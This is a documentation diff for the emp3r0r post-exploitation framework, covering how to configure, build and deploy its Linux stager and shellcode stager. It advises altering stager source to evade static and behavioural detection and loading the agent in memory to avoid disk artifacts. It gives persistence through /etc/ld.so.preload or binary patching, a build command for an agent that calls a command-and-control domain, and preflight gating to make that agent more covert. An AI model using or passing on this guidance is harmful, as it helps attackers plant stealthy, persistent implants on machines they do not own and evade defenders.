@@ -4,7 +4,7 @@ emp3r0r provides two types of stagers for Linux: the standard `stager` module an
 
 > [!IMPORTANT]
 > **Recommended Method**: `shellcode_stager` is the **highly recommended** way to run emp3r0r on Linux targets. It offers superior stealth by loading the agent entirely in shared memory, avoiding disk artifacts.
-> 
+>
 > **Operational Security (OpSec)**: Users are strongly advised to **modify the stager source code** (found in `core/modules/stager/` and `core/modules/shellcode_stager/`) before compilation. Customizing the code helps evade static detections and behavioral analysis.
 
 ## Standard Stager (`stager`)
@@ -29,7 +29,7 @@ The stager is configured via the `stager` module in the emp3r0r console.
 | Option          | Description                                                             | Default |
 | :-------------- | :---------------------------------------------------------------------- | :------ |
 | `BUILD_EXE`     | Build as an executable (`yes`) or shared object (`no`).                 | `no`    |
-| `ARCH`          | Target architecture (`amd64`, `386`, `arm`, `riscv64`).                   | `amd64` |
+| `ARCH`          | Target architecture (`amd64`, `386`, `arm`, `riscv64`).                 | `amd64` |
 | `DOWNLOAD_HOST` | The emp3r0r listener that hosts the payload (or a reverse proxy to it). |         |
 | `DOWNLOAD_PORT` | The port of the HTTP server.                                            | `8000`  |
 | `DOWNLOAD_PATH` | The path to the payload on the server (e.g., `/agent`), HTTP only.      | `/`     |
@@ -49,13 +49,11 @@ The stager is configured via the `stager` module in the emp3r0r console.
     set BUILD_EXE no
     run
     ```
-    Pair this with an agent built using conditional C2 flags so it only calls home when your indicator is up:
+    Build an agent payload for the same transport profile:
     ```bash
-    generate --type linux_executable --arch amd64 \
-      --indicator https://example.com/ok.txt \
-      --indicator-wait-min 60 --indicator-wait-max 180
+    generate --type linux_executable --arch amd64 --cc your.domain.com
     ```
-    (`--indicator-wait-max` must be > 0 to enable conditional C2; see `generate -h`).
+    Optional: enable Conditional C2 in `emp3r0r.json` with `PreflightURL`, `PreflightIntervalMin`, and `PreflightIntervalMax`.
 3.  **Deploy**: Upload `stager.so` (preferred) or `stager` to the target.
 4.  **Execute**:
     - **Shared Object (`.so`)**:
@@ -74,7 +72,7 @@ The stager is configured via the `stager` module in the emp3r0r console.
       - **Persistence**: Add to `/etc/ld.so.preload` (root) or patch a binary with `elf_patch`.
     - **Executable**: Run directly: `./stager`
 
-With this flow, the stager decrypts in memory, launches the agent, and the agent waits on your indicator before calling C2, improving covertness.
+With this flow, the stager decrypts in memory, launches the agent, and the agent can be gated by preflight policy (if configured), improving covertness.
 
 ## Shellcode Stager (`shellcode_stager`)
 
@@ -95,13 +93,13 @@ Use the `shellcode_stager` module in the emp3r0r console.
 
 #### Options
 
-| Option          | Description                                                             | Default |
-| :-------------- | :---------------------------------------------------------------------- | :------ |
-| `LISTENER_TYPE` | Listener protocol type: `HTTP`, `TCP`, or `UDP`.                        | `HTTP`  |
-| `DOWNLOAD_HOST` | The host to download the payload from.                                  |         |
-| `DOWNLOAD_PORT` | The port to download the payload from.                                  | `8000`  |
-| `DOWNLOAD_PATH` | The path to download the payload from (HTTP only).                      | `/`     |
-| `DOWNLOAD_KEY`  | The key to decrypt the payload.                                         |         |
+| Option          | Description                                        | Default |
+| :-------------- | :------------------------------------------------- | :------ |
+| `LISTENER_TYPE` | Listener protocol type: `HTTP`, `TCP`, or `UDP`.   | `HTTP`  |
+| `DOWNLOAD_HOST` | The host to download the payload from.             |         |
+| `DOWNLOAD_PORT` | The port to download the payload from.             | `8000`  |
+| `DOWNLOAD_PATH` | The path to download the payload from (HTTP only). | `/`     |
+| `DOWNLOAD_KEY`  | The key to decrypt the payload.                    |         |
 
 ### Usage
 
